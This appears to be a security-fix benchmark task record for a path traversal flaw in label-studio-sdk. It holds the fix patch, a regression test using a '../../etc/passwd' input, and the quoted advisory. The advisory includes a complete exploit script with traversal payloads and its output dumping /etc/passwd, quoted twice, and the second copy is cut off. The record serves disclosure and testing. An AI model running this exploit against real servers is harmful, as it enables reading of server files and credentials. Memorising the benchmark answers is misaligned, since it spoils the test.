@@ -1,0 +1,224 @@
+{
+  "id": "PYSEC-2026-1506",
+  "aliases": [
+    "CVE-2025-25295",
+    "GHSA-rgv9-w7jp-m23g"
+  ],
+  "cwes": [
+    "unknown"
+  ],
+  "severity": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N",
+  "package": "label-studio-sdk",
+  "repo": {
+    "owner": "HumanSignal",
+    "name": "label-studio-sdk",
+    "url": "https://github.com/HumanSignal/label-studio-sdk"
+  },
+  "base_commit": "67e5b197108fc7ae482e3d12d8ff0a61f2d5f4bf",
+  "fix_commit": "4a9715c6b0b619371e89c09ea8d1c86ce5c880df",
+  "python_requires": "",
+  "changed_source_files": [
+    "src/label_studio_sdk/_extensions/label_studio_tools/core/utils/io.py",
+    "src/label_studio_sdk/converter/utils.py"
+  ],
+  "changed_test_files": [
+    "tests/custom/label_studio_tools/test_get_local_path.py"
+  ],
+  "source_patch": "diff --git a/src/label_studio_sdk/_extensions/label_studio_tools/core/utils/io.py b/src/label_studio_sdk/_extensions/label_studio_tools/core/utils/io.py\nindex 2c7fb08..a65b6dc 100644\n--- a/src/label_studio_sdk/_extensions/label_studio_tools/core/utils/io.py\n+++ b/src/label_studio_sdk/_extensions/label_studio_tools/core/utils/io.py\n@@ -37,6 +37,17 @@ def get_cache_dir():\n     return cache_dir\n \n \n+def safe_build_path(base_dir: str, user_path: str) -> str:\n+    combined_path = os.path.join(base_dir, user_path)\n+    absolute_path = os.path.abspath(combined_path)\n+    base_dir_abs = os.path.abspath(base_dir)\n+\n+    if os.path.commonpath([absolute_path, base_dir_abs]) != base_dir_abs:\n+        raise ValueError(f\"Invalid path: {user_path}\")\n+\n+    return absolute_path\n+\n+\n def get_local_path(\n     url,\n     cache_dir=None,\n@@ -103,7 +114,7 @@ def get_local_path(\n     # instead of downloading them from LS instance\n     if is_local_storage_file:\n         filepath = url.split(\"?d=\")[1]\n-        filepath = os.path.join(LOCAL_FILES_DOCUMENT_ROOT, filepath)\n+        filepath = safe_build_path(LOCAL_FILES_DOCUMENT_ROOT, filepath)\n         if os.path.exists(filepath):\n             logger.debug(\n                 f\"Local Storage file path exists locally, use it as a local file: {filepath}\"\ndiff --git a/src/label_studio_sdk/converter/utils.py b/src/label_studio_sdk/converter/utils.py\nindex 3e2b285..36de5a9 100644\n--- a/src/label_studio_sdk/converter/utils.py\n+++ b/src/label_studio_sdk/converter/utils.py\n@@ -21,6 +21,7 @@ from lxml import etree\n from nltk.tokenize.treebank import TreebankWordTokenizer\n \n from label_studio_sdk._extensions.label_studio_tools.core.utils.params import get_env\n+from label_studio_sdk._extensions.label_studio_tools.core.utils.io import safe_build_path\n \n logger = logging.getLogger(__name__)\n \n@@ -148,7 +149,7 @@ def download(\n     if is_uploaded_file:\n         upload_dir = _get_upload_dir(project_dir, upload_dir)\n         filename = urllib.parse.unquote(url.replace(\"/data/upload/\", \"\"))\n-        filepath = os.path.join(upload_dir, filename)\n+        filepath = safe_build_path(upload_dir, filename)\n         logger.debug(\n             f\"Copy {filepath} to {output_dir}\".format(\n                 filepath=filepath, output_dir=output_dir\n@@ -165,7 +166,7 @@ def download(\n     if is_local_file:\n         filename, dir_path = url.split(\"/data/\", 1)[-1].split(\"?d=\")\n         dir_path = str(urllib.parse.unquote(dir_path))\n-        filepath = os.path.join(LOCAL_FILES_DOCUMENT_ROOT, dir_path)\n+        filepath = safe_build_path(LOCAL_FILES_DOCUMENT_ROOT, dir_path)\n         if not os.path.exists(filepath):\n             raise FileNotFoundError(filepath)\n         if download_resources:\n",
+  "test_patch": "diff --git a/tests/custom/label_studio_tools/test_get_local_path.py b/tests/custom/label_studio_tools/test_get_local_path.py\nindex 4d3b444..37f80f9 100644\n--- a/tests/custom/label_studio_tools/test_get_local_path.py\n+++ b/tests/custom/label_studio_tools/test_get_local_path.py\n@@ -1,4 +1,6 @@\n import pytest\n+import os\n+\n from unittest.mock import patch\n from label_studio_sdk._extensions.label_studio_tools.core.utils.io import (\n     get_local_path,\n@@ -6,6 +8,7 @@ from label_studio_sdk._extensions.label_studio_tools.core.utils.io import (\n )\n \n \n+\n def os_path_exists(url):\n     return False\n \n@@ -68,3 +71,26 @@ def test_get_local_path(mock_get_data_dir, mock_get_cache_dir, url, expected):\n         )\n         print(\"\\n ==> get_local_path = \", x)\n         assert x == expected\n+\n+\n+@pytest.mark.parametrize(\n+    \"url, raises_error\",\n+    [\n+        # Valid local file\n+        (\"/data/local-files?d=my_dir/1.jpg\", False),\n+        # Attempted directory traversal\n+        (\"/data/local-files?d=../../etc/passwd\", True),\n+    ],\n+)\n+@patch(\"label_studio_sdk._extensions.label_studio_tools.core.utils.io.get_data_dir\", return_value=\"test-data-dir/\")\n+@patch(\"label_studio_sdk._extensions.label_studio_tools.core.utils.io.get_cache_dir\", return_value=\"test-data-dir/.cache/label-studio\")\n+@patch(\"label_studio_sdk._extensions.label_studio_tools.core.utils.io.LOCAL_FILES_DOCUMENT_ROOT\", \"/my_files\")\n+def test_get_local_path_safe_build(mock_data_dir, mock_cache_dir, url, raises_error):\n+    # Mock file-existence checks so the call proceeds to path-building logic\n+    with patch(\"os.path.exists\", return_value=True):\n+        if raises_error:\n+            with pytest.raises(ValueError, match=\"Invalid path\"):\n+                result = get_local_path(url, access_token=\"secret\", hostname=\"http://app.heartex.com\")\n+        else:\n+            local_path = get_local_path(url, access_token=\"secret\", hostname=\"http://app.heartex.com\")\n+            assert \"my_dir/1.jpg\" in local_path\n",
+  "summary": "Label Studio has a Path Traversal Vulnerability via image Field",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `label-studio-sdk` has a security vulnerability (unknown). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.custom.label_studio_tools.test_get_local_path::test_get_local_path_safe_build[/data/local-files?d=../../etc/passwd-True]"
+  ],
+  "p2p_tests": [
+    "tests.custom.label_studio_tools.test_get_local_path::test_get_local_path[/data/local-files?d=my_dir/1.jpg-test-data-dir/.cache/label-studio/3e01c002__1.jpg]",
+    "tests.custom.label_studio_tools.test_get_local_path::test_get_local_path[/data/local-files?d=my_dir/2.jpg-test-data-dir/.cache/label-studio/6ed75663__2.jpg]",
+    "tests.custom.label_studio_tools.test_get_local_path::test_get_local_path[/data/upload/5/1.jpg-test-data-dir/.cache/label-studio/ce6a9ac7__1.jpg]",
+    "tests.custom.label_studio_tools.test_get_local_path::test_get_local_path[/upload/5/1.jpg-test-data-dir/.cache/label-studio/ce6a9ac7__1.jpg]",
+    "tests.custom.label_studio_tools.test_get_local_path::test_get_local_path[azure-blob://bucket/prefix/1.jpg-test-data-dir/.cache/label-studio/1a4dc8b3__1.jpg]",
+    "tests.custom.label_studio_tools.test_get_local_path::test_get_local_path[gs://bucket/prefix/1.jpg-test-data-dir/.cache/label-studio/1e2682e4__1.jpg]",
+    "tests.custom.label_studio_tools.test_get_local_path::test_get_local_path[http://example.com/1.jpg-test-data-dir/.cache/label-studio/52ede693__1.jpg]",
+    "tests.custom.label_studio_tools.test_get_local_path::test_get_local_path[s3://bucket/prefix/1.jpg-test-data-dir/.cache/label-studio/4fca0572__1.jpg]",
+    "tests.custom.label_studio_tools.test_get_local_path::test_get_local_path[upload/5/1.jpg-test-data-dir/.cache/label-studio/ce6a9ac7__1.jpg]",
+    "tests.custom.label_studio_tools.test_get_local_path::test_get_local_path_safe_build[/data/local-files?d=my_dir/1.jpg-False]"
+  ],
+  "test_files": [
+    "tests/custom/label_studio_tools/test_get_local_path.py"
+  ],
+  "python": "3.11",
+  "n_before_pass": 10,
+  "n_after_pass": 11,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "annotated-types==0.8.0",
+    "anyio==4.16.0",
+    "appdirs==1.4.4",
+    "argcomplete==3.7.2",
+    "attrs==26.1.0",
+    "black==26.10.1",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "click==8.5.1",
+    "cloudpickle==3.1.2",
+    "datamodel-code-generator==0.26.1",
+    "defusedxml==0.7.1",
+    "dnspython==2.9.2",
+    "email-validator==2.3.0",
+    "Faker==40.54.0",
+    "freezegun==1.5.5",
+    "genson==1.4.0",
+    "h11==0.16.0",
+    "httpcore==1.0.9",
+    "httpx==0.28.1",
+    "idna==3.20",
+    "ijson==3.6.0",
+    "inflect==5.6.2",
+    "iniconfig==2.3.1",
+    "isort==5.13.2",
+    "Jinja2==3.1.6",
+    "joblib==1.6.0",
+    "jsf==0.11.2",
+    "jsonschema==4.26.0",
+    "jsonschema-specifications==2025.9.1",
+    "lxml==6.1.3",
+    "MarkupSafe==3.0.4",
+    "mock==5.2.0",
+    "mypy_extensions==1.2.0",
+    "nltk==3.10.4",
+    "nose==1.3.7",
+    "numpy==1.26.4",
+    "packaging==26.3",
+    "pandas==3.0.6",
+    "pathspec==1.1.1",
+    "pillow==13.0.0",
+    "pip==24.0",
+    "platformdirs==4.14.5",
+    "pluggy==1.7.0",
+    "pydantic==2.14.3",
+    "pydantic_core==2.50.4",
+    "Pygments==2.21.0",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==4.0.0",
+    "pytokens==0.4.1",
+    "PyYAML==6.0.3",
+    "referencing==0.37.0",
+    "regex==2026.11.9",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "rpds-py==2026.9.1",
+    "rstr==3.2.2",
+    "setuptools==79.0.1",
+    "smart_open==9.0.3",
+    "tqdm==4.70.1",
+    "typing-inspection==0.4.5",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "ujson==6.1.0",
+    "urllib3==2.8.0",
+    "wheel==0.46.3",
+    "wrapt==2.5.2",
+    "xmljson==0.2.1"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "PYSEC-2026-1506",
+      "summary": "Label Studio has a Path Traversal Vulnerability via image Field",
+      "details": "## Description\nA path traversal vulnerability in Label Studio SDK versions prior to 1.0.10 allows unauthorized file access outside the intended directory structure. Label Studio versions before 1.16.0 specified SDK versions prior to 1.0.10 as dependencies, and the issue was confirmed in Label Studio version 1.13.2.dev0; therefore, Label Studio users should upgrade to 1.16.0 or newer to mitigate it. The flaw exists in the VOC, COCO and YOLO export functionalites. These functions invoke a `download` function on the `label-studio-sdk` python package, which fails to validate file paths when processing image references during task exports:\n\n```python\ndef download(\n    url,\n    output_dir,\n    filename=None,\n    project_dir=None,\n    return_relative_path=False,\n    upload_dir=None,\n    download_resources=True,\n):\n    is_local_file = url.startswith(\"/data/\") and \"?d=\" in url\n    is_uploaded_file = url.startswith(\"/data/upload\")\n\n    if is_uploaded_file:\n        upload_dir = _get_upload_dir(project_dir, upload_dir)\n        filename = urllib.parse.unquote(url.replace(\"/data/upload/\", \"\"))\n        filepath = os.path.join(upload_dir, filename)\n        logger.debug(\n            f\"Copy {filepath} to {output_dir}\".format(\n                filepath=filepath, output_dir=output_dir\n            )\n        )\n        if download_resources:\n            shutil.copy(filepath, output_dir)\n        if return_relative_path:\n            return os.path.join(\n                os.path.basename(output_dir), os.path.basename(filename)\n            )\n        return filepath\n\n    if is_local_file:\n        filename, dir_path = url.split(\"/data/\", 1)[-1].split(\"?d=\")\n        dir_path = str(urllib.parse.unquote(dir_path))\n        filepath = os.path.join(LOCAL_FILES_DOCUMENT_ROOT, dir_path)\n        if not os.path.exists(filepath):\n            raise FileNotFoundError(filepath)\n        if download_resources:\n            shutil.copy(filepath, output_dir)\n        return filepath\n```\n\nBy creating tasks with path traversal sequences in the image field, an attacker can force the application to read files from arbitrary server filesystem locations when exporting projects in any of the mentioned formats.\n\nNote that there are two different possible code paths leading to this result, one for the `is_uploaded_file` and another one for the `is_local_file`.\n\n## Steps to Reproduce\n1. Login to Label Studio\n2. Create project with image labeling configuration\n3. If the `data/media/upload` directory doesn't exists yet, upload an image to force the server to create it\n4. Create task with path traversal in image field\n   \n    4.1. To trigger the `is_uploaded_file` code path:\n   ```json\n   {\n     \"data\": {\n       \"text\": \"test\",\n       \"image\": \"/data/upload/../../../../../etc/passwd\"\n     }\n   }\n   ```\n    4.2. To trigger the `is_local_file` code path:\n   ```json\n   {\n     \"data\": {\n       \"text\": \"test\",\n       \"image\": \"/data/local-files/?d=../../../etc/passwd\"\n     }\n   }\n   ```\n6. Export project using VOC, YOLO or COCO formats. The server will return a Zip file in any of the three cases, for example:\n   ```\n   GET /api/projects/1/export?exportType=VOC&download_all_tasks=true&download_resources=true\n   ```\n7. Download the generated Zip file. The server's /etc/passwd file will be at `images/passwd` on the Zip file.\n\n\nAlternatively, use the following exploit code, updating the `BASE_URL`, `USERNAME` and `PASSWORD` variables. Please note that the code will attempt to create a new user, but if the user exists and the credentials are valid, it will still work. Modify `METHOD` and `EXPORT_TYPE` to test the different code paths and export formats:\n\n```python\nimport requests\nfrom bs4 import BeautifulSoup\nimport io\nimport zipfile\n\n\nBASE_URL = \"http://xbow-app-1:8000\"\nUSERNAME = \"<email>\"\nPASSWORD = \"Test123!@#\"\nMETHOD = \"is_uploaded_file\" # Valid values: \"is_uploaded_file\" or \"is_local_file\"\nEXPORT_TYPE = \"VOC\"         # Valid values: \"VOC\", \"COCO\" or \"YOLO\"\n\nprint(\"Signing up...\")\nurl = \"%s/user/signup/\" % BASE_URL\nsession = requests.Session()\n\n# First get the CSRF token\nresponse = session.get(url)\nsoup = BeautifulSoup(response.text, 'html.parser')\ncsrf_token = soup.find('input', {'name': 'csrfmiddlewaretoken'})['value']\nprint(f\"Got CSRF token: {csrf_token}\")\n\n# Prepare registration data\ndata = {\n    'csrfmiddlewaretoken': csrf_token,\n    'email': USERNAME,\n    'password': PASSWORD,\n    'allow_newsletters': 'false',\n    'allow_newsletters_visual': 'false'\n}\n\nheaders = {\n    'Referer': url,\n    'Content-Type': 'application/x-www-form-urlencoded',\n}\n\n# Submit the registration request\nresponse = session.post(url, data=data, headers=headers)\nprint(f\"User registration response status code: {response.status_code}\\n\")\n\n# Login\nprint(\"Logging in...\")\nurl = \"%s/user/login\" % BASE_URL\n\n# Attempt login with our credentials\nlogin_data = {\n    'csrfmiddlewaretoken': csrf_token,\n    'email': USERNAME,\n    'password': PASSWORD,\n}\n\nheaders = {\n    'Referer': url,\n    'Content-Type': 'application/x-www-form-urlencoded',\n}\n\nresponse = session.post(url, data=login_data, headers=headers)\n\nprint(f\"Login response status code: {response.status_code}\")\n\n# Check if we got any tokens in the response\nprint(\"\\nCookies after login:\")\nfor cookie in session.cookies:\n    print(f\"{cookie.name}: {cookie.value}\")\n\n\n# We will use these headers moving forward\nheaders = {\n    'Content-Type': 'application/json',\n    'X-CSRFToken': session.cookies['csrftoken']\n}\n\n# Creat a project to then create a task associated to it\nprint(\"\\nCreating project...\")\n# Try to create a project with a file upload configuration\nproject_data = {\n    \"title\": \"File Upload Test\",\n    \"description\": \"Testing file upload functionality\",\n    \"label_config\": \"\"\"\n    <View>\n      <Image name=\"image\" value=\"$image\"/>\n      <Text name=\"text\" value=\"$text\"/>\n      <Choices name=\"choice\" toName=\"image\">\n        <Choice value=\"yes\"/>\n        <Choice value=\"no\"/>\n      </Choices>\n    </View>\n    \"\"\"\n}\nresponse = session.post(\"%s/api/projects/\" % BASE_URL, json=project_data, headers=headers)\nif response.status_code != 201:\n    print(\"Problem creating project, aborting\")\n    exit(0)    \nproject_id = response.json()['id']\nprint(f\"Project ID: {project_id}\\n\")\n\n# Create task using a filename to later abuse a path traversal vulnerability during file export\nprint(f\"Creating task with method {METHOD} (defaults to is_local_file)...\")\ntask_data = {}\nif (METHOD == \"is_uploaded_file\"):\n    task_data[\"data\"] = {\n            \"text\": \"test\",\n            \"image\": \"/data/upload/../../../../../etc/passwd\"    # Trigger for is_uploaded_file\n    }\nelse:\n    task_data[\"data\"] = {\n            \"text\": \"test\",\n            \"image\": \"/data/local-files/?d=../../../etc/passwd\" # Trigger for is_local_file\n    }\nresponse = session.post(f\"{BASE_URL}/api/projects/{project_id}/tasks\", json=task_data, headers=headers)\nif response.status_code != 201:\n    print(\"Problem creating task, aborting\")\n    exit(0)    \ntask_id = response.json()['id']\nprint(f\"Task created successfully, task id: {task_id}\\n\")\n\n# Issue a dummy upload request to force the creation of the ~/data/images/upload folder\nresponse = session.post(f\"{BASE_URL}/api/projects/{project_id}/import?commit_to_project=false\", files={\"bar.png\":\"data\"})\n\n# Request the server to generate a zip with all of the project information and files (works for YOLO, COCO or VOC)\nresponse = session.get(f\"{BASE_URL}/api/projects/{project_id}/export?exportType={EXPORT_TYPE}&download_all_tasks=true&download_resources=true\")\nif (response.status_code != 200):\n    print(\"Couldn't fetch export file\")\n    exit(0)\n\nfile_like_object = io.BytesIO(response.content)\nzipfile_ob = zipfile.ZipFile(file_like_object)\nprint(\"Dumping /etc/passwd file contents:\")\nprint(zipfile_ob.read(\"images/passwd\").decode(\"utf-8\"))\n\n```\n\nOutput:\n\n```\n$ python3 studio-min.py\nSigning up...\nGot CSRF token: CQXYq1qbQ5jMG2FjQfzodC3i6weiIMq9T6lqhBQLT94sbcLKOg0ZeZxep7hPKLM6\nUser registration response status code: 200\n\nLogging in...\nLogin response status code: 200\n\nCookies after login:\ncsrftoken: PsEKLHstcGIXDFCP3OGQGCwKUFOdlN33\nsessionid: .eJxVj8tyhSAQRP-FtVrIQ8Dl3ecbqAEGNRqwRKvyqPx7JHUXyXKme7rnfJFrCWQkTDHlpYit1jq2AiVrgQpoqZYATvSMu540JB8TpOUTziUnu69k7BuyQTntlqcl3aPiSklquOoUZ7pnoiEWrnO2V8HD_lbVnD87B37FVIXwCmnKnc_pPBbXVUv3VEv3kgNuj6f3X8AMZb6vTaQQuaaoghCOBqFMuJ8egjdGGu4oiMCDdkpHGEQMWhoXNUM59D5Q5-_QFXG3b1hhJgy2AkXYCt51BUupzPi-L8cHGen3D57HZCg:1tbQOv:nomwczhhTvAaXMoyRrO30lWR5UkGi7AqiUHKyshQJ30\n\nCreating project...\nProject ID: 10\n\nCreating task with method is_uploaded_file (defaults to is_local_file)...\nTask created successfully, task id: 10\n\nDumping /etc/passwd file contents:\nroot:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:/dev:/usr/sbin/nologin\nsync:x:4:65534:sync:/bin:/bin/sync\ngames:x:5:60:games:/usr/games:/usr/sbin/nologin\nman:x:6:12:man:/var/cache/man:/usr/sbin/nologin\nlp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin\nmail:x:8:8:mail:/var/mail:/usr/sbin/nologin\nnews:x:9:9:news:/var/spool/news:/usr/sbin/nologin\nuucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin\nproxy:x:13:13:proxy:/bin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nbackup:x:34:34:backup:/var/backups:/usr/sbin/nologin\nlist:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin\nirc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin\ngnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin\nnobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\n_apt:x:100:65534::/nonexistent:/usr/sbin/nologin\n nginx:x:999:999:nginx user:/nonexistent:/usr/sbin/nologin\n```\n\n## Mitigations\n- Validate and sanitize file paths\n- Add an allowlist of directories and file types\n- Implement file access controls\n- Use randomized file names and secure file storage abstraction\n\n## Impact\nAuthentication-required vulnerability allowing arbitrary file reads from the server filesystem. Potential exposure of sensitive information like configuration files, credentials, and confidential data.",
+      "aliases": [
+        "CVE-2025-25295",
+        "GHSA-rgv9-w7jp-m23g"
+      ],
+      "published": "2026-07-07T14:34:49.624634Z",
+      "modified": "2026-07-07T17:47:15.943958116Z",
+      "severity": null,
+      "cwe_ids": [],
+      "affected": [
+        {
+          "package": "label-studio-sdk",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "1.0.10"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/HumanSignal/label-studio/security/advisories/GHSA-rgv9-w7jp-m23g"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-25295"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/HumanSignal/label-studio-sdk/commit/4a9715c6b0b619371e89c09ea8d1c86ce5c880df"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/HumanSignal/label-studio-sdk"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://pypi.org/project/label-studio-sdk"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://github.com/advisories/GHSA-rgv9-w7jp-m23g"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-1506",
+      "related_advisories": [
+        {
+          "id": "GHSA-rgv9-w7jp-m23g",
+          "summary": "Label Studio has a Path Traversal Vulnerability via image Field",
+          "details": "## Description\nA path traversal vulnerability in Label Studio SDK versions prior to 1.0.10 allows unauthorized file access outside the intended directory structure. Label Studio versions before 1.16.0 specified SDK versions prior to 1.0.10 as dependencies, and the issue was confirmed in Label Studio version 1.13.2.dev0; therefore, Label Studio users should upgrade to 1.16.0 or newer to mitigate it. The flaw exists in the VOC, COCO and YOLO export functionalites. These functions invoke a `download` function on the `label-studio-sdk` python package, which fails to validate file paths when processing image references during task exports:\n\n```python\ndef download(\n    url,\n    output_dir,\n    filename=None,\n    project_dir=None,\n    return_relative_path=False,\n    upload_dir=None,\n    download_resources=True,\n):\n    is_local_file = url.startswith(\"/data/\") and \"?d=\" in url\n    is_uploaded_file = url.startswith(\"/data/upload\")\n\n    if is_uploaded_file:\n        upload_dir = _get_upload_dir(project_dir, upload_dir)\n        filename = urllib.parse.unquote(url.replace(\"/data/upload/\", \"\"))\n        filepath = os.path.join(upload_dir, filename)\n        logger.debug(\n            f\"Copy {filepath} to {output_dir}\".format(\n                filepath=filepath, output_dir=output_dir\n            )\n        )\n        if download_resources:\n            shutil.copy(filepath, output_dir)\n        if return_relative_path:\n            return os.path.join(\n                os.path.basename(output_dir), os.path.basename(filename)\n            )\n        return filepath\n\n    if is_local_file:\n        filename, dir_path = url.split(\"/data/\", 1)[-1].split(\"?d=\")\n        dir_path = str(urllib.parse.unquote(dir_path))\n        filepath = os.path.join(LOCAL_FILES_DOCUMENT_ROOT, dir_path)\n        if not os.path.exists(filepath):\n            raise FileNotFoundError(filepath)\n        if download_resources:\n            shutil.copy(filepath, output_dir)\n        return filepath\n```\n\nBy creating tasks with path traversal sequences in the image field, an attacker can force the application to read files from arbitrary server filesystem locations when exporting projects in any of the mentioned formats.\n\nNote that there are two different possible code paths leading to this result, one for the `is_uploaded_file` and another one for the `is_local_file`.\n\n## Steps to Reproduce\n1. Login to Label Studio\n2. Create project with image labeling configuration\n3. If the `data/media/upload` directory doesn't exists yet, upload an image to force the server to create it\n4. Create task with path traversal in image field\n   \n    4.1. To trigger the `is_uploaded_file` code path:\n   ```json\n   {\n     \"data\": {\n       \"text\": \"test\",\n       \"image\": \"/data/upload/../../../../../etc/passwd\"\n     }\n   }\n   ```\n    4.2. To trigger the `is_local_file` code path:\n   ```json\n   {\n     \"data\": {\n       \"text\": \"test\",\n       \"image\": \"/data/local-files/?d=../../../etc/passwd\"\n     }\n   }\n   ```\n6. Export project using VOC, YOLO or COCO formats. The server will return a Zip file in any of the three cases, for example:\n   ```\n   GET /api/projects/1/export?exportType=VOC&download_all_tasks=true&download_resources=true\n   ```\n7. Download the generated Zip file. The server's /etc/passwd file will be at `images/passwd` on the Zip file.\n\n\nAlternatively, use the following exploit code, updating the `BASE_URL`, `USERNAME` and `PASSWORD` variables. Please note that the code will attempt to create a new user, but if the user exists and the credentials are valid, it will still work. Modify `METHOD` and `EXPORT_TYPE` to test the different code paths and export formats:\n\n```python\nimport requests\nfrom bs4 import BeautifulSoup\nimport io\nimport zipfile\n\n\nBASE_URL = \"http://xbow-app-1:8000\"\nUSERNAME = \"<email>\"\nPASSWORD = \"Test123!@#\"\nMETHOD = \"is_uploaded_file\" # Valid values: \"is_uploaded_file\" or \"is_local_file\"\nEXPORT_TYPE = \"VOC\"         # Valid values: \"VOC\", \"COCO\" or \"YOLO\"\n\nprint(\"Signing up...\")\nurl = \"%s/user/signup/\" % BASE_URL\nsession = requests.Session()\n\n# First get the CSRF token\nresponse = session.get(url)\nsoup = BeautifulSoup(response.text, 'html.parser')\ncsrf_token = soup.find('input', {'name': 'csrfmiddlewaretoken'})['value']\nprint(f\"Got CSRF token: {csrf_token}\")\n\n# Prepare registration data\ndata = {\n    'csrfmiddlewaretoken': csrf_token,\n    'email': USERNAME,\n    'password': PASSWORD,\n    'allow_newsletters': 'false',\n    'allow_newsletters_visual': 'false'\n}\n\nheaders = {\n    'Referer': url,\n    'Content-Type': 'application/x-www-form-urlencoded',\n}\n\n# Submit the registration request\nresponse = session.post(url, data=data, headers=headers)\nprint(f\"User registration response status code: {response.status_code}\\n\")\n\n# Login\nprint(\"Logging in...\")\nurl = \"%s/user/login\" % BASE_URL\n\n# Attempt login with our credentials\nlogin_data = {\n    'csrfmiddlewaretoken': csrf_token,\n    'email': USERNAME,\n    'password': PASSWORD,\n}\n\nheaders = {\n    'Referer': url,\n    'Content-Type': 'application/x-www-form-urlencoded',\n}\n\nresponse = session.post(url, data=login_data, headers=headers)\n\nprint(f\"Login response status code: {response.status_code}\")\n\n# Check if we got any tokens in the response\nprint(\"\\nCookies after login:\")\nfor cookie in session.cookies:\n    print(f\"{cookie.name}: {cookie.value}\")\n\n\n# We will use these headers moving forward\nheaders = {\n    'Content-Type': 'application/json',\n    'X-CSRFToken': session.cookies['csrftoken']\n}\n\n# Creat a project to then create a task associated to it\nprint(\"\\nCreating project...\")\n# Try to create a project with a file upload configuration\nproject_data = {\n    \"title\": \"File Upload Test\",\n    \"description\": \"Testing file upload functionality\",\n    \"label_config\": \"\"\"\n    <View>\n      <Image name=\"image\" value=\"$image\"/>\n      <Text name=\"text\" value=\"$text\"/>\n      <Choices name=\"choice\" toName=\"image\">\n        <Choice value=\"yes\"/>\n        <Choice value=\"no\"/>\n      </Choices>\n    </View>\n    \"\"\"\n}\nresponse = session.post(\"%s/api/projects/\" % BASE_URL, json=project_data, headers=headers)\nif response.status_code != 201:\n    print(\"Problem creating project, aborting\")\n    exit(0)    \nproject_id = response.json()['id']\nprint(f\"Project ID: {project_id}\\n\")\n\n# Create task using a filename to later abuse a path traversal vulnerability during file export\nprint(f\"Creating task with method {METHOD} (defaults to is_local_file)...\")\ntask_data = {}\nif (METHOD == \"is_uploaded_file\"):\n    task_data[\"data\"] = {\n            \"text\": \"test\",\n            \"image\": \"/data/upload/../../../../../etc/passwd\"    # Trigger for is_uploaded_file\n    }\nelse:\n    task_data[\"data\"] = {\n            \"text\": \"test\",\n            \"image\": \"/data/local-files/?d=../../../etc/passwd\" # Trigger for is_local_file\n    }\nresponse = session.post(f\"{BASE_URL}/api/projects/{project_id}/tasks\", json=task_data, headers=headers)\nif response.status_code != 201:\n    print(\"Problem creating task, aborting\")\n    exit(0)    \ntask_id = response.json()['id']\nprint(f\"Task created successfully, task id: {task_id}\\n\")\n\n# Issue a dummy upload request to force the creation of the ~/data/images/upload folder\nresponse = session.post(f\"{BASE_URL}/api/projects/{project_id}/import?commit_to_project=false\", files={\"bar.png\":\"data\"})\n\n# Request the server to generate a zip with all of the project information and files (works for YOLO, COCO or VOC)\nresponse = session.get(f\"{BASE_URL}/api/projects/{project_id}/export?exportType={EXPORT_TYPE}&download_all_tasks=true&download_resources=true\")\nif (response.status_code != 200):\n    print(\"Couldn't fetch export file\")\n    exit(0)\n\nfile_like_object = io.BytesIO(response.content)\nzipfile_ob = zipfile.ZipFile(file_like_object)\nprint(\"Dumping /etc/passwd file contents:\")\nprint(zipfile_ob.read(\"images/passwd\").decode(\"utf-8\"))\n\n```\n\nOutput:\n\n```\n$ python3 studio-min.py\nSigning up...\nGot CSRF token: CQXYq1qbQ5jMG2FjQfzodC3i6weiIMq9T6lqhBQLT94sbcLKOg0ZeZxep7hPKLM6\nUser registration response status code: 200\n\nLogging in...\nLogin response status code: 200\n\nCookies after login:\ncsrftoken: PsEKLHstcGIXDFCP3OGQGCwKUFOdlN33\nsessionid: .eJxVj8tyhSAQRP-FtVrIQ8Dl3ecbqAEGNRqwRKvyqPx7JHUXyXKme7rnfJFrCWQkTDHlpYit1jq2AiVrgQpoqZYATvSMu540JB8TpOUTziUnu69k7BuyQTntlqcl3aPiSklquOoUZ7pnoiEWrnO2V8HD_lbVnD87B37FVIXwCmnKnc_pPBbXVUv3VEv3kgNuj6f3X8AMZb6vTaQQuaaoghCOBqFMuJ8egjdGGu4oiMCDdkpHGEQMWhoXNUM59D5Q5-_QFXG3b1hhJgy2AkXYCt51BUupzPi-L8cHGen3D57HZCg:1tbQOv:nomwczhhTvAaXMoyRrO30lWR5UkGi7AqiUHKyshQJ30\n\nCreating project...\nProject ID: 10\n\nCreating task with method is_uploaded_file (defaults to is_local_file)...\nTask created successfully, task id: 10\n\nDumping /etc/passwd file 